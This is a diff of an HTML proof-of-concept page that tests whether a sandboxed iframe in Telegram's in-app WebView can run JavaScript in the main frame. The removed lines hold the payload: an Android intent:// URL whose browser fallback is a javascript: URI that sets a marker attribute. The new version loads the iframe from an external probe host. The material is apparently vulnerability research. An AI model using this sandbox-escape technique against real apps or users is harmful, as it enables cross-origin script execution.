@@ -6,28 +6,55 @@
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Telegram WebView Security Test</title>
 <style>
-body{font-family:Arial;padding:22px;background:#f3f5f8;color:#172033}
-.card{background:white;padding:20px;border-radius:14px}
-button{padding:15px;background:#1769aa;color:white;border:0;border-radius:9px;width:100%;font-size:16px}
-#result{padding:15px;margin-top:15px;background:#eee;border-radius:8px}
-iframe{width:100%;height:110px;border:1px solid #aaa;margin-top:15px}
+body {
+  font-family: Arial, sans-serif;
+  padding: 20px;
+  background: #f3f5f8;
+  color: #172033;
+}
+.card {
+  background: white;
+  padding: 18px;
+  border-radius: 12px;
+}
+#result {
+  padding: 14px;
+  margin: 15px 0;
+  background: #eee;
+  border-radius: 8px;
+}
+iframe {
+  width: 100%;
+  height: 260px;
+  border: 2px solid #888;
+  border-radius: 8px;
+}
 </style>
 </head>
 <body>
 <div class="card">
 <h2>Telegram WebView PoC</h2>
-<p>Controlled security test – no user data access.</p>
-<p>Test status:</p>
+<p>Main page – Origin A</p>
 <div id="result">WAITING_FOR_TEST</div>
-<iframe id="probe" sandbox="allow-scripts"></iframe>
+
+<iframe
+  id="probe"
+  title="Cross-origin test frame"
+  sandbox="allow-scripts"
+  src="https://telegram-webview-probe.ossama-enrn.workers.dev/">
+</iframe>
 </div>
 
 <script>
 const result = document.getElementById("result");
 
 const observer = new MutationObserver(() => {
-  if (document.documentElement.getAttribute("data-tg-poc") === "EXECUTED") {
-    result.textContent = "PASS: MAIN FRAME JAVASCRIPT EXECUTED";
+  if (
+    document.documentElement.getAttribute("data-tg-poc")
+    === "EXECUTED"
+  ) {
+    result.textContent =
+      "MAIN FRAME JAVASCRIPT EXECUTED";
     result.style.background = "#b9f6ca";
   }
 });
@@ -36,31 +63,6 @@ observer.observe(document.documentElement, {
   attributes: true,
   attributeFilter: ["data-tg-poc"]
 });
-
-document.getElementById("probe").srcdoc = `
-<!DOCTYPE html>
-<html>
-<body style="font-family:Arial;text-align:center;padding:10px">
-<p>Untrusted sandboxed iframe</p>
-<button id="go">Run controlled test</button>
-<script>
-document.getElementById("go").onclick = function() {
-  const fallback =
-    'javascript:document.documentElement.setAttribute("data-tg-poc","EXECUTED")';
-
-  const intent =
-    'intent://example.invalid/#Intent;' +
-    'scheme=https;' +
-    'package=com.example.telegrampoc.nohandler;' +
-    'S.browser_fallback_url=' +
-    encodeURIComponent(fallback) +
-    ';end';
-
-  location.href = intent;
-};
-<\/script>
-</body>
-</html>`;
 </script>
 </body>
 </html>
